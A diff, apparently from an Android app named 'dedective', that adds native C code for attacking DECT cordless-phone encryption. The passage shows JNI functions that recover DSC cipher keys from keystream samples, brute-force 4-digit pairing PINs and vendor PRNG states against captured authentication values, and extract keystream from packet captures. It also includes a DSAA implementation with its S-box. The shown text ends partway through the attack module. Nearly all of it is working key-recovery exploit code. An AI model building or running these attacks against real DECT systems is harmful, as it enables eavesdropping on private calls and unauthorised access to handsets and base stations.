@@ -1,0 +1,3680 @@
+diff --git a/android/app/build.gradle.kts b/android/app/build.gradle.kts
+index 62da05e..021c0e0 100644
+--- a/android/app/build.gradle.kts
++++ b/android/app/build.gradle.kts
+@@ -14,6 +14,16 @@ android {
+         targetSdk = 36
+         versionCode = 1
+         versionName = "0.3.0"
++
++        externalNativeBuild {
++            cmake {
++                cFlags += listOf("-O3", "-fomit-frame-pointer")
++            }
++        }
++
++        ndk {
++            abiFilters += listOf("arm64-v8a", "armeabi-v7a", "x86_64")
++        }
+     }
+ 
+     val customDebugKeystore = file("${rootDir}/debug.keystore")
+@@ -52,6 +62,12 @@ android {
+         compose = true
+     }
+ 
++    externalNativeBuild {
++        cmake {
++            path = file("src/main/cpp/CMakeLists.txt")
++        }
++    }
++
+     packaging {
+         resources {
+             excludes += "/META-INF/{AL2.0,LGPL2.1}"
+diff --git a/android_new/android/app/src/main/cpp/CMakeLists.txt b/android/app/src/main/cpp/CMakeLists.txt
+new file mode 100644
+index 0000000..6c4572b
+--- /dev/null
++++ b/android/app/src/main/cpp/CMakeLists.txt
+@@ -0,0 +1,43 @@
++cmake_minimum_required(VERSION 3.22.1)
++project(dedective_native LANGUAGES C)
++
++set(CMAKE_C_STANDARD 11)
++set(CMAKE_C_STANDARD_REQUIRED ON)
++
++add_library(dedective_native SHARED
++    dedective_jni.c
++    dsc_cipher.c
++    dsc_collector.c
++    dsc_solver.c
++    dsaa.c
++    dsaa_attack.c
++)
++
++target_include_directories(dedective_native PRIVATE
++    "${CMAKE_CURRENT_SOURCE_DIR}"
++)
++
++target_compile_options(dedective_native PRIVATE
++    -O3
++    -Wall
++    -Wextra
++    -Wno-unused-parameter
++)
++
++# OpenMP acceleration (bit-sliced DSC solver + PRNG/combo sweeps)
++find_package(OpenMP C QUIET)
++if(OpenMP_C_FOUND)
++    target_link_libraries(dedective_native PRIVATE OpenMP::OpenMP_C)
++    if(ANDROID)
++        target_link_options(dedective_native PRIVATE -static-openmp)
++    endif()
++endif()
++
++# Android 15/16 (16 KB ELF page alignment) + NDK log & math
++if(ANDROID)
++    target_link_options(dedective_native PRIVATE -Wl,-z,max-page-size=16384)
++    find_library(log-lib log)
++    target_link_libraries(dedective_native PRIVATE ${log-lib} m)
++else()
++    target_link_libraries(dedective_native PRIVATE m)
++endif()
+diff --git a/android_new/android/app/src/main/cpp/dedective_jni.c b/android/app/src/main/cpp/dedective_jni.c
+new file mode 100644
+index 0000000..4db1213
+--- /dev/null
++++ b/android/app/src/main/cpp/dedective_jni.c
+@@ -0,0 +1,448 @@
++#include <jni.h>
++#include <ctype.h>
++#include <stdbool.h>
++#include <stdint.h>
++#include <stdio.h>
++#include <stdlib.h>
++#include <string.h>
++#include <time.h>
++
++#ifdef _OPENMP
++#include <omp.h>
++#endif
++
++#include "dsc_cipher.h"
++#include "dsc_collector.h"
++#include "dsc_solver.h"
++#include "dsaa.h"
++#include "dsaa_attack.h"
++
++static bool parse_hex_bytes(const char *hex, uint8_t *out, size_t expected_bytes) {
++    if (!hex || !out) return false;
++    size_t nibbles = 0;
++    uint8_t cur = 0;
++    for (const char *p = hex; *p; p++) {
++        char c = *p;
++        if (c == ':' || c == '-' || c == ' ' || c == '\t' || c == '\r' || c == '\n')
++            continue;
++        int v = -1;
++        if (c >= '0' && c <= '9') v = c - '0';
++        else if (c >= 'a' && c <= 'f') v = 10 + (c - 'a');
++        else if (c >= 'A' && c <= 'F') v = 10 + (c - 'A');
++        else return false;
++
++        if (nibbles >= expected_bytes * 2u) return false;
++        if ((nibbles & 1u) == 0u) {
++            cur = (uint8_t)(v << 4);
++        } else {
++            out[nibbles / 2u] = (uint8_t)(cur | (uint8_t)v);
++        }
++        nibbles++;
++    }
++    return nibbles == expected_bytes * 2u;
++}
++
++static void format_hex64(const uint8_t ck[DSC_KEY_BYTES], char out[17]) {
++    static const char hex[] = "0123456789ABCDEF";
++    for (int i = 0; i < DSC_KEY_BYTES; i++) {
++        out[2 * i]     = hex[(ck[i] >> 4) & 0x0Fu];
++        out[2 * i + 1] = hex[ck[i] & 0x0Fu];
++    }
++    out[16] = '\0';
++}
++
++static double wall_sec_now(void) {
++#ifdef _OPENMP
++    return omp_get_wtime();
++#else
++    struct timespec ts;
++    clock_gettime(CLOCK_MONOTONIC, &ts);
++    return (double)ts.tv_sec + (double)ts.tv_nsec * 1e-9;
++#endif
++}
++
++JNIEXPORT jstring JNICALL
++Java_com_dedective_app_core_NativeCryptoAttack_nativeSolveKs(
++        JNIEnv *env, jobject thiz, jstring ksPath) {
++    (void)thiz;
++    if (!ksPath) return NULL;
++    const char *path = (*env)->GetStringUTFChars(env, ksPath, NULL);
++    if (!path) return NULL;
++
++    dsc_ks_sample_t *samples = NULL;
++    size_t count = dsc_solver_load_samples(path, &samples);
++    (*env)->ReleaseStringUTFChars(env, ksPath, path);
++
++    if (count == 0 || !samples) {
++        free(samples);
++        return NULL;
++    }
++
++    uint8_t ck[DSC_KEY_BYTES] = {0};
++    const char *preset = NULL;
++    bool ok = dsc_solver_try_default_keys(samples, count, ck, &preset);
++    if (!ok) {
++        ok = dsc_solver_recover_key(samples, count, ck);
++    }
++    free(samples);
++
++    if (!ok) return NULL;
++    char hex[17];
++    format_hex64(ck, hex);
++    return (*env)->NewStringUTF(env, hex);
++}
++
++JNIEXPORT jstring JNICALL
++Java_com_dedective_app_core_NativeCryptoAttack_nativeCheckWordlist(
++        JNIEnv *env, jobject thiz, jstring ksPath, jstring wordlistPath) {
++    (void)thiz;
++    if (!ksPath || !wordlistPath) return NULL;
++    const char *kpath = (*env)->GetStringUTFChars(env, ksPath, NULL);
++    const char *wpath = (*env)->GetStringUTFChars(env, wordlistPath, NULL);
++    if (!kpath || !wpath) {
++        if (kpath) (*env)->ReleaseStringUTFChars(env, ksPath, kpath);
++        if (wpath) (*env)->ReleaseStringUTFChars(env, wordlistPath, wpath);
++        return NULL;
++    }
++
++    dsc_ks_sample_t *samples = NULL;
++    size_t count = dsc_solver_load_samples(kpath, &samples);
++    (*env)->ReleaseStringUTFChars(env, ksPath, kpath);
++
++    if (count == 0 || !samples) {
++        (*env)->ReleaseStringUTFChars(env, wordlistPath, wpath);
++        free(samples);
++        return NULL;
++    }
++
++    uint8_t ck[DSC_KEY_BYTES] = {0};
++    const char *preset = NULL;
++    bool found = dsc_solver_try_default_keys(samples, count, ck, &preset);
++
++    if (!found) {
++        FILE *wl = fopen(wpath, "r");
++        if (wl) {
++            char line[256];
++            while (fgets(line, sizeof(line), wl)) {
++                if (line[0] == '#' || line[0] == '\n' || line[0] == '\r') continue;
++                if (parse_hex_bytes(line, ck, DSC_KEY_BYTES)) {
++                    if (dsc_solver_verify_key(ck, samples, count)) {
++                        found = true;
++                        break;
++                    }
++                }
++            }
++            fclose(wl);
++        }
++    }
++
++    (*env)->ReleaseStringUTFChars(env, wordlistPath, wpath);
++    free(samples);
++
++    if (!found) return NULL;
++    char hex[17];
++    format_hex64(ck, hex);
++    return (*env)->NewStringUTF(env, hex);
++}
++
++JNIEXPORT jstring JNICALL
++Java_com_dedective_app_core_NativeCryptoAttack_nativePinSweep(
++        JNIEnv *env, jobject thiz,
++        jstring rsPairHex, jstring rsAuthHex, jstring randFHex, jstring res1Hex) {
++    (void)thiz;
++    if (!rsPairHex || !rsAuthHex || !randFHex || !res1Hex) return NULL;
++
++    const char *s_rsp  = (*env)->GetStringUTFChars(env, rsPairHex, NULL);
++    const char *s_rsa  = (*env)->GetStringUTFChars(env, rsAuthHex, NULL);
++    const char *s_rf   = (*env)->GetStringUTFChars(env, randFHex, NULL);
++    const char *s_res1 = (*env)->GetStringUTFChars(env, res1Hex, NULL);
++
++    uint8_t rs_pair[8] = {0};
++    dsaa_auth_capture_t auth;
++    memset(&auth, 0, sizeof(auth));
++
++    bool valid = s_rsp && s_rsa && s_rf && s_res1 &&
++                 parse_hex_bytes(s_rsp, rs_pair, 8) &&
++                 parse_hex_bytes(s_rsa, auth.rs, 8) &&
++                 parse_hex_bytes(s_rf, auth.rand_f, 8) &&
++                 parse_hex_bytes(s_res1, auth.res1, 4);
++
++    if (s_rsp)  (*env)->ReleaseStringUTFChars(env, rsPairHex, s_rsp);
++    if (s_rsa)  (*env)->ReleaseStringUTFChars(env, rsAuthHex, s_rsa);
++    if (s_rf)   (*env)->ReleaseStringUTFChars(env, randFHex, s_rf);
++    if (s_res1) (*env)->ReleaseStringUTFChars(env, res1Hex, s_res1);
++
++    if (!valid) return NULL;
++
++    char pin[5] = {0};
++    uint8_t ck[DSC_KEY_BYTES] = {0};
++    if (!dsaa_search_4digit_pin(rs_pair, &auth, pin, ck)) {
++        return NULL;
++    }
++
++    char hex[17];
++    format_hex64(ck, hex);
++    char out[64];
++    snprintf(out, sizeof(out), "PIN:%s|CK:%s", pin, hex);
++    return (*env)->NewStringUTF(env, out);
++}
++
++JNIEXPORT jstring JNICALL
++Java_com_dedective_app_core_NativeCryptoAttack_nativePrngSweep(
++        JNIEnv *env, jobject thiz,
++        jstring pinOrAc, jstring rsAuthHex, jstring randFHex, jstring res1Hex) {
++    (void)thiz;
++    if (!pinOrAc || !rsAuthHex || !randFHex || !res1Hex) return NULL;
++
++    const char *s_pin  = (*env)->GetStringUTFChars(env, pinOrAc, NULL);
++    const char *s_rsa  = (*env)->GetStringUTFChars(env, rsAuthHex, NULL);
++    const char *s_rf   = (*env)->GetStringUTFChars(env, randFHex, NULL);
++    const char *s_res1 = (*env)->GetStringUTFChars(env, res1Hex, NULL);
++
++    dsaa_auth_capture_t auth;
++    memset(&auth, 0, sizeof(auth));
++    size_t pin_len = s_pin ? strlen(s_pin) : 0;
++
++    bool valid = s_pin && pin_len > 0 && s_rsa && s_rf && s_res1 &&
++                 parse_hex_bytes(s_rsa, auth.rs, 8) &&
++                 parse_hex_bytes(s_rf, auth.rand_f, 8) &&
++                 parse_hex_bytes(s_res1, auth.res1, 4);
++
++    uint8_t ck[DSC_KEY_BYTES] = {0};
++    uint8_t xv = 0;
++    uint16_t cnt = 0;
++    bool ok = false;
++    if (valid) {
++        ok = dsaa_search_vendor_a_prng((const uint8_t *)s_pin, pin_len, &auth, ck, &xv, &cnt);
++    }
++
++    if (s_pin)  (*env)->ReleaseStringUTFChars(env, pinOrAc, s_pin);
++    if (s_rsa)  (*env)->ReleaseStringUTFChars(env, rsAuthHex, s_rsa);
++    if (s_rf)   (*env)->ReleaseStringUTFChars(env, randFHex, s_rf);
++    if (s_res1) (*env)->ReleaseStringUTFChars(env, res1Hex, s_res1);
++
++    if (!ok) return NULL;
++    char hex[17];
++    format_hex64(ck, hex);
++    char out[96];
++    snprintf(out, sizeof(out), "XOR:%02X|CNT:%04X|CK:%s", xv, cnt, hex);
++    return (*env)->NewStringUTF(env, out);
++}
++
++JNIEXPORT jstring JNICALL
++Java_com_dedective_app_core_NativeCryptoAttack_nativeComboSweep(
++        JNIEnv *env, jobject thiz,
++        jstring rsAuthHex, jstring randFHex, jstring res1Hex,
++        jint pinStart, jint pinEnd) {
++    (void)thiz;
++    if (!rsAuthHex || !randFHex || !res1Hex) return NULL;
++
++    const char *s_rsa  = (*env)->GetStringUTFChars(env, rsAuthHex, NULL);
++    const char *s_rf   = (*env)->GetStringUTFChars(env, randFHex, NULL);
++    const char *s_res1 = (*env)->GetStringUTFChars(env, res1Hex, NULL);
++
++    dsaa_auth_capture_t auth;
++    memset(&auth, 0, sizeof(auth));
++    bool valid = s_rsa && s_rf && s_res1 &&
++                 parse_hex_bytes(s_rsa, auth.rs, 8) &&
++                 parse_hex_bytes(s_rf, auth.rand_f, 8) &&
++                 parse_hex_bytes(s_res1, auth.res1, 4);
++
++    if (s_rsa)  (*env)->ReleaseStringUTFChars(env, rsAuthHex, s_rsa);
++    if (s_rf)   (*env)->ReleaseStringUTFChars(env, randFHex, s_rf);
++    if (s_res1) (*env)->ReleaseStringUTFChars(env, res1Hex, s_res1);
++
++    if (!valid) return NULL;
++
++    char pin[5] = {0};
++    uint8_t xv = 0;
++    uint16_t cnt = 0;
++    uint8_t ck[DSC_KEY_BYTES] = {0};
++    if (!dsaa_search_combo_pin_prng((int)pinStart, (int)pinEnd, &auth, pin, &xv, &cnt, ck)) {
++        return NULL;
++    }
++
++    char hex[17];
++    format_hex64(ck, hex);
++    char out[96];
++    snprintf(out, sizeof(out), "PIN:%s|XOR:%02X|CNT:%04X|CK:%s", pin, xv, cnt, hex);
++    return (*env)->NewStringUTF(env, out);
++}
++
++JNIEXPORT jint JNICALL
++Java_com_dedective_app_core_NativeCryptoAttack_nativeExtractSilenceKsFromPcap(
++        JNIEnv *env, jobject thiz, jstring pcapPath, jstring outKsPath) {
++    (void)thiz;
++    if (!pcapPath || !outKsPath) return -1;
++    const char *pp = (*env)->GetStringUTFChars(env, pcapPath, NULL);
++    const char *kp = (*env)->GetStringUTFChars(env, outKsPath, NULL);
++    if (!pp || !kp) {
++        if (pp) (*env)->ReleaseStringUTFChars(env, pcapPath, pp);
++        if (kp) (*env)->ReleaseStringUTFChars(env, outKsPath, kp);
++        return -1;
++    }
++
++    FILE *fp = fopen(pp, "rb");
++    if (!fp) {
++        (*env)->ReleaseStringUTFChars(env, pcapPath, pp);
++        (*env)->ReleaseStringUTFChars(env, outKsPath, kp);
++        return -2;
++    }
++
++    uint8_t ghdr[24];
++    if (fread(ghdr, 1, 24, fp) != 24) {
++        fclose(fp);
++        (*env)->ReleaseStringUTFChars(env, pcapPath, pp);
++        (*env)->ReleaseStringUTFChars(env, outKsPath, kp);
++        return -3;
++    }
++
++    dsc_collector_t col;
++    if (!dsc_collector_open(&col, NULL, kp)) {
++        fclose(fp);
++        (*env)->ReleaseStringUTFChars(env, pcapPath, pp);
++        (*env)->ReleaseStringUTFChars(env, outKsPath, kp);
++        return -4;
++    }
++
++    uint32_t mfn_by_dir[2] = {0, 0};
++    uint8_t  last_fn[2]    = {0xFF, 0xFF};
++    uint8_t  pkt[512];
++    uint8_t  rhdr[16];
++
++    while (fread(rhdr, 1, 16, fp) == 16) {
++        uint32_t incl_len = (uint32_t)rhdr[8] |
++                            ((uint32_t)rhdr[9] << 8) |
++                            ((uint32_t)rhdr[10] << 16) |
++                            ((uint32_t)rhdr[11] << 24);
++        if (incl_len > sizeof(pkt)) {
++            if (fseek(fp, (long)incl_len, SEEK_CUR) != 0) break;
++            continue;
++        }
++        if (fread(pkt, 1, incl_len, fp) != incl_len) break;
++        if (incl_len < 72u) continue;
++        if (pkt[12] != 0x23u || pkt[13] != 0x23u) continue;
++
++        uint8_t fn = pkt[17] & 0x0Fu;
++        bool is_pp = (pkt[22] == 0x16u && pkt[23] == 0x75u);
++        int d = is_pp ? 1 : 0;
++        if (last_fn[d] != 0xFFu && fn < last_fn[d]) {
++            mfn_by_dir[d] = (mfn_by_dir[d] + 1u) & 0xFFFFFFu;
++        }
++        last_fn[d] = fn;
++
++        uint64_t iv = dsc_build_iv_basic(fn, mfn_by_dir[d]);
++        dsc_direction_t dir = is_pp ? DSC_DIR_PP_TO_FP : DSC_DIR_FP_TO_PP;
++        dsc_collector_try_b_silence(&col, iv, dir, &pkt[32]);
++    }
++
++    int extracted = (int)col.ks_count;
++    dsc_collector_close(&col);
++    fclose(fp);
++    (*env)->ReleaseStringUTFChars(env, pcapPath, pp);
++    (*env)->ReleaseStringUTFChars(env, outKsPath, kp);
++    return extracted;
++}
++
++JNIEXPORT jstring JNICALL
++Java_com_dedective_app_core_NativeCryptoAttack_nativeBenchmark(
++        JNIEnv *env, jobject thiz, jint log2Keys) {
++    (void)thiz;
++    int bits = (int)log2Keys;
++    if (bits < 10) bits = 10;
++    if (bits > 28) bits = 28;
++    uint64_t nkeys = 1ULL << bits;
++
++    double dsc_dt = 0.0, dsc_kps = 0.0;
++    dsc_solver_benchmark(nkeys, &dsc_dt, &dsc_kps);
++
++    dsaa_auth_capture_t auth;
++    memset(&auth, 0xA5, sizeof(auth));
++    uint8_t rs_pair[8] = {0x11, 0x22, 0x33, 0x44, 0x55, 0x66, 0x77, 0x88};
++    uint8_t ac[16] = {'1', '2', '3', '4', 0};
++    const uint32_t dsaa_iters = 100000u;
++    double t0 = wall_sec_now();
++    volatile uint32_t hits = 0;
++    #pragma omp parallel for reduction(+:hits) schedule(static)
++    for (uint32_t i = 0; i < dsaa_iters; i++) {
++        uint8_t rs_tmp[8];
++        memcpy(rs_tmp, rs_pair, 8);
++        rs_tmp[0] ^= (uint8_t)(i & 0xFFu);
++        rs_tmp[1] ^= (uint8_t)((i >> 8) & 0xFFu);
++        if (dsaa_verify_ac_candidate(ac, 4, rs_tmp, &auth, NULL, NULL)) hits++;
++    }
++    double dsaa_dt = wall_sec_now() - t0;
++    if (dsaa_dt < 1e-6) dsaa_dt = 1e-6;
++    double dsaa_rate = (double)dsaa_iters / dsaa_dt;
++    (void)hits;
++
++    int threads = 1;
++#ifdef _OPENMP
++    threads = omp_get_max_threads();
++#endif
++
++    char out[256];
++    snprintf(out, sizeof(out),
++             "Threads: %d | DSC: %.2f Mkeys/s (2^30 ~%.1fs, 2^34 ~%.1fs) | DSAA: %.1f kAuth/s",
++             threads,
++             dsc_kps / 1e6,
++             1073741824.0 / dsc_kps,
++             17179869184.0 / dsc_kps,
++             dsaa_rate / 1e3);
++    return (*env)->NewStringUTF(env, out);
++}
++
++JNIEXPORT jboolean JNICALL
++Java_com_dedective_app_core_NativeCryptoAttack_nativeAppendSilenceSample(
++        JNIEnv *env, jobject thiz,
++        jstring outKsPath, jlong iv, jboolean isPp, jbyteArray bCipher) {
++    (void)thiz;
++    if (!outKsPath || !bCipher) return JNI_FALSE;
++    jsize blen = (*env)->GetArrayLength(env, bCipher);
++    if (blen < DSC_BFIELD_BYTES) return JNI_FALSE;
++
++    const char *kp = (*env)->GetStringUTFChars(env, outKsPath, NULL);
++    if (!kp) return JNI_FALSE;
++
++    jbyte b_raw[DSC_BFIELD_BYTES];
++    (*env)->GetByteArrayRegion(env, bCipher, 0, DSC_BFIELD_BYTES, b_raw);
++
++    static const uint8_t scrt[8][31] = {
++        {0x3B,0xCD,0x21,0x5D,0x88,0x65,0xBD,0x44,0xEF,0x34,0x85,0x76,0x21,0x96,0xF5,
++         0x13,0xBC,0xD2,0x15,0xD8,0x86,0x5B,0xD4,0x4E,0xF3,0x48,0x57,0x62,0x19,0x6F,0x51},
++        {0x32,0xDE,0xA2,0x77,0x9A,0x42,0xBB,0x10,0xCB,0x7A,0x89,0xDE,0x69,0x0A,0xEC,
++         0x43,0x2D,0xEA,0x27,0x79,0xA4,0x2B,0xB1,0x0C,0xB7,0xA8,0x9D,0xE6,0x90,0xAE,0xC4},
++        {0x2D,0xEA,0x27,0x79,0xA4,0x2B,0xB1,0x0C,0xB7,0xA8,0x9D,0xE6,0x90,0xAE,0xC4,
++         0x32,0xDE,0xA2,0x77,0x9A,0x42,0xBB,0x10,0xCB,0x7A,0x89,0xDE,0x69,0x0A,0xEC,0x43},
++        {0x27,0x79,0xA4,0x2B,0xB1,0x0C,0xB7,0xA8,0x9D,0xE6,0x90,0xAE,0xC4,0x32,0xDE,
++         0xA2,0x77,0x9A,0x42,0xBB,0x10,0xCB,0x7A,0x89,0xDE,0x69,0x0A,0xEC,0x43,0x2D,0xEA},
++        {0x19,0x6F,0x51,0x3B,0xCD,0x21,0x5D,0x88,0x65,0xBD,0x44,0xEF,0x34,0x85,0x76,
++         0x21,0x96,0xF5,0x13,0xBC,0xD2,0x15,0xD8,0x86,0x5B,0xD4,0x4E,0xF3,0x48,0x57,0x62},
++        {0x13,0xBC,0xD2,0x15,0xD8,0x86,0x5B,0xD4,0x4E,0xF3,0x48,0x57,0x62,0x19,0x6F,
++         0x51,0x3B,0xCD,0x21,0x5D,0x88,0x65,0xBD,0x44,0xEF,0x34,0x85,0x76,0x21,0x96,0xF5},
++        {0x0C,0xB7,0xA8,0x9D,0xE6,0x90,0xAE,0xC4,0x32,0xDE,0xA2,0x77,0x9A,0x42,0xBB,
++         0x10,0xCB,0x7A,0x89,0xDE,0x69,0x0A,0xEC,0x43,0x2D,0xEA,0x27,0x79,0xA4,0x2B,0xB1},
++        {0x79,0xA4,0x2B,0xB1,0x0C,0xB7,0xA8,0x9D,0xE6,0x90,0xAE,0xC4,0x32,0xDE,0xA2,
++         0x77,0x9A,0x42,0xBB,0x10,0xCB,0x7A,0x89,0xDE,0x69,0x0A,0xEC,0x43,0x2D,0xEA,0x27},
++    };
++
++    dsc_ks_sample_t smp;
++    memset(&smp, 0, sizeof(smp));
++    smp.iv   = ((uint64_t)iv) & 0x7FFFFFFFFULL;
++    smp.dir  = isPp ? (uint8_t)DSC_DIR_PP_TO_FP : (uint8_t)DSC_DIR_FP_TO_PP;
++    smp.type = (uint8_t)DSC_SAMPLE_B_SILENCE;
++    uint8_t fn_mod = (uint8_t)(smp.iv & 0x07u);
++    for (int i = 0; i < DSC_BFIELD_BYTES; i++) {
++        uint8_t plain_scr = (uint8_t)(0xFFu ^ scrt[fn_mod][i % 31]);
++        smp.keystream[i] = (uint8_t)(((uint8_t)b_raw[i]) ^ plain_scr);
++    }
++
++    FILE *fp = fopen(kp, "ab");
++    jboolean ok = JNI_FALSE;
++    if (fp) {
++        if (fwrite(&smp, sizeof(smp), 1, fp) == 1) ok = JNI_TRUE;
++        fclose(fp);
++    }
++    (*env)->ReleaseStringUTFChars(env, outKsPath, kp);
++    return ok;
++}
+diff --git a/android_new/android/app/src/main/cpp/dsaa.c b/android/app/src/main/cpp/dsaa.c
+new file mode 100644
+index 0000000..324c322
+--- /dev/null
++++ b/android/app/src/main/cpp/dsaa.c
+@@ -0,0 +1,126 @@
++#include "dsaa.h"
++#include <string.h>
++
++static const uint8_t dsaa_sbox[256] = {
++    0xb0, 0x68, 0x6f, 0xf6, 0x7d, 0xe8, 0x16, 0x85, 0x39, 0x7c, 0x7f, 0xde, 0x43, 0xf0, 0x59, 0xa9,
++    0xfb, 0x80, 0x32, 0xae, 0x5f, 0x25, 0x8c, 0xf5, 0x94, 0x6b, 0xd8, 0xea, 0x88, 0x98, 0xc2, 0x29,
++    0xcf, 0x3a, 0x50, 0x96, 0x1c, 0x08, 0x95, 0xf4, 0x82, 0x37, 0x0a, 0x56, 0x2c, 0xff, 0x4f, 0xc4,
++    0x60, 0xa5, 0x83, 0x21, 0x30, 0xf8, 0xf3, 0x28, 0xfa, 0x93, 0x49, 0x34, 0x42, 0x78, 0xbf, 0xfc,
++    0x61, 0xc6, 0xf1, 0xa7, 0x1a, 0x53, 0x03, 0x4d, 0x86, 0xd3, 0x04, 0x87, 0x7e, 0x8f, 0xa0, 0xb7,
++    0x31, 0xb3, 0xe7, 0x0e, 0x2f, 0xcc, 0x69, 0xc3, 0xc0, 0xd9, 0xc8, 0x13, 0xdc, 0x8b, 0x01, 0x52,
++    0xc1, 0x48, 0xef, 0xaf, 0x73, 0xdd, 0x5c, 0x2e, 0x19, 0x91, 0xdf, 0x22, 0xd5, 0x3d, 0x0d, 0xa3,
++    0x58, 0x81, 0x3e, 0xfd, 0x62, 0x44, 0x24, 0x2d, 0xb6, 0x8d, 0x5a, 0x05, 0x17, 0xbe, 0x27, 0x54,
++    0x5d, 0x9d, 0xd6, 0xad, 0x6c, 0xed, 0x64, 0xce, 0xf2, 0x72, 0x3f, 0xd4, 0x46, 0xa4, 0x10, 0xa2,
++    0x3b, 0x89, 0x97, 0x4c, 0x6e, 0x74, 0x99, 0xe4, 0xe3, 0xbb, 0xee, 0x70, 0x00, 0xbd, 0x65, 0x20,
++    0x0f, 0x7a, 0xe9, 0x9e, 0x9b, 0xc7, 0xb5, 0x63, 0xe6, 0xaa, 0xe1, 0x8a, 0xc5, 0x07, 0x06, 0x1e,
++    0x5e, 0x1d, 0x35, 0x38, 0x77, 0x14, 0x11, 0xe2, 0xb9, 0x84, 0x18, 0x9f, 0x2a, 0xcb, 0xda, 0xf7,
++    0xa6, 0xb2, 0x66, 0x7b, 0xb1, 0x9c, 0x6d, 0x6a, 0xf9, 0xfe, 0xca, 0xc9, 0xa8, 0x41, 0xbc, 0x79,
++    0xdb, 0xb8, 0x67, 0xba, 0xac, 0x36, 0xab, 0x92, 0x4b, 0xd7, 0xe5, 0x9a, 0x76, 0xcd, 0x15, 0x1f,
++    0x4e, 0x4a, 0x57, 0x71, 0x1b, 0x55, 0x09, 0x51, 0x33, 0x0c, 0xb4, 0x8e, 0x2b, 0xe0, 0xd0, 0x5b,
++    0x47, 0x75, 0x45, 0x40, 0x02, 0xd1, 0x3c, 0xec, 0x23, 0xeb, 0x0b, 0xd2, 0xa1, 0x90, 0x26, 0x12
++};
++
++static const uint8_t mix_factor[3][8] = {
++    { 2, 2, 2, 2, 3, 3, 3, 3 },
++    { 2, 2, 3, 3, 2, 2, 3, 3 },
++    { 2, 3, 2, 3, 2, 3, 2, 3 }
++};
++
++static const uint8_t mix_index[3][8] = {
++    { 4, 5, 6, 7, 0, 1, 2, 3 },
++    { 2, 3, 0, 1, 6, 7, 4, 5 },
++    { 1, 0, 3, 2, 5, 4, 7, 6 }
++};
++
++static void bitperm(uint8_t start, uint8_t step, uint8_t *key) {
++    uint8_t copy[8];
++    memcpy(copy, key, 8);
++    memset(key, 0, 8);
++    for (unsigned int i = 0; i < 64; i++) {
++        key[start / 8] |= (uint8_t)(((copy[i / 8] & (1u << (i % 8))) >> (i % 8)) << (start % 8));
++        start = (uint8_t)((start + step) % 64);
++    }
++}
++
++static void mix(uint8_t alg, uint8_t *key) {
++    uint8_t copy[8];
++    memcpy(copy, key, 8);
++    for (unsigned int i = 0; i < 8; i++) {
++        key[i] = (uint8_t)(copy[mix_index[alg][i]] + mix_factor[alg][i] * copy[i]);
++    }
++}
++
++static void sub(uint8_t *s, const uint8_t *t) {
++    for (unsigned int i = 0; i < 8; i++) {
++        s[i] = dsaa_sbox[s[i] ^ t[i]];
++    }
++}
++
++static void cassable(uint8_t start, uint8_t step, uint8_t *t, uint8_t *s) {
++    for (unsigned int i = 0; i < 2; i++) {
++        bitperm(start, step, t);
++        sub(s, t);
++        mix(0, s);
++
++        bitperm(start, step, t);
++        sub(s, t);
++        mix(1, s);
++
++        bitperm(start, step, t);
++        sub(s, t);
++        mix(2, s);
++    }
++}
++
++static void step1(uint8_t *rnd, uint8_t *key) {
++    uint8_t tmp[8];
++    memcpy(tmp, rnd, 8);
++    cassable(46, 35, tmp, key);
++    cassable(25, 47, key, rnd);
++    memcpy(key, rnd, 8);
++}
++
++static void step2(uint8_t *rnd, uint8_t *key) {
++    uint8_t tmp[8];
++    memcpy(tmp, rnd, 8);
++    cassable(60, 27, tmp, key);
++    cassable(55, 39, key, rnd);
++    memcpy(key, rnd, 8);
++}
++
++static void rev_bytes(uint8_t *v, uint8_t n) {
++    for (unsigned int i = 0; i < n / 2; i++) {
++        uint8_t tmp = v[i];
++        v[i] = v[n - i - 1];
++        v[n - i - 1] = tmp;
++    }
++}
++
++void dsaa_calc(const uint8_t k[DSAA_KEY_BYTES],
++               const uint8_t r[DSAA_RAND_BYTES],
++               uint8_t e[DSAA_OUT_BYTES]) {
++    uint8_t key[16];
++    uint8_t rnd[8];
++    uint8_t a[8];
++    uint8_t b[8];
++
++    memcpy(key, k, sizeof(key));
++    rev_bytes(key, 16);
++    memcpy(rnd, r, sizeof(rnd));
++    rev_bytes(rnd, 8);
++
++    step1(rnd, key + 4);
++    memcpy(a, key + 4, 8);
++    memcpy(key + 4, key + 12, 4);
++    memcpy(b, a, 8);
++
++    step2(b, key);
++
++    rev_bytes(a, 8);
++    rev_bytes(key, 4);
++    rev_bytes(key + 4, 4);
++
++    memcpy(e, key + 4, 4);
++    memcpy(e + 4, a, 8);
++    memcpy(e + 12, key, 4);
++}
+diff --git a/android_new/android/app/src/main/cpp/dsaa.h b/android/app/src/main/cpp/dsaa.h
+new file mode 100644
+index 0000000..d50213b
+--- /dev/null
++++ b/android/app/src/main/cpp/dsaa.h
+@@ -0,0 +1,23 @@
++#ifndef DSAA_H
++#define DSAA_H
++
++#include <stdint.h>
++
++#ifdef __cplusplus
++extern "C" {
++#endif
++
++#define DSAA_KEY_BYTES  16 /* 128-bit key (e.g. K or KS) */
++#define DSAA_RAND_BYTES  8 /* 64-bit random value (RS or RAND_F) */
++#define DSAA_OUT_BYTES  16 /* 128-bit output (UAK, KS, or RES1||DCK) */
++
++/* Compute DSAA(r, k) -> 16-byte output e (A11/A12/A21) */
++void dsaa_calc(const uint8_t k[DSAA_KEY_BYTES],
++               const uint8_t r[DSAA_RAND_BYTES],
++               uint8_t e[DSAA_OUT_BYTES]);
++
++#ifdef __cplusplus
++}
++#endif
++
++#endif /* DSAA_H */
+diff --git a/android_new/android/app/src/main/cpp/dsaa_attack.c b/android/app/src/main/cpp/dsaa_attack.c
+new file mode 100644
+index 0000000..380e3ce
+--- /dev/null
++++ b/android/app/src/main/cpp/dsaa_attack.c
+@@ -0,0 +1,180 @@
++#include "dsaa_attack.h"
++#include <stdio.h>
++#include <string.h>
++#ifdef _OPENMP
++#include <omp.h>
++#endif
++
++/* Expand an arbitrary-length PIN/AC (1..16 bytes) into 128-bit K per ETSI EN 300 175-7 */
++static void ac_to_k(const uint8_t *ac, size_t ac_len, uint8_t k[16]) {
++    memset(k, 0, 16);
++    if (!ac || ac_len == 0) return;
++    if (ac_len > 16) ac_len = 16;
++    for (size_t i = 0; i < 16; i++) {
++        k[i] = ac[i % ac_len];
++    }
++}
++
++bool dsaa_verify_ac_candidate(const uint8_t ac[16],
++                              size_t ac_len,
++                              const uint8_t rs_pairing[8],
++                              const dsaa_auth_capture_t *auth,
++                              uint8_t dck_out[DSC_KEY_BYTES],
++                              uint8_t ck_out[DSC_KEY_BYTES]) {
++    if (!ac || !rs_pairing || !auth) return false;
++
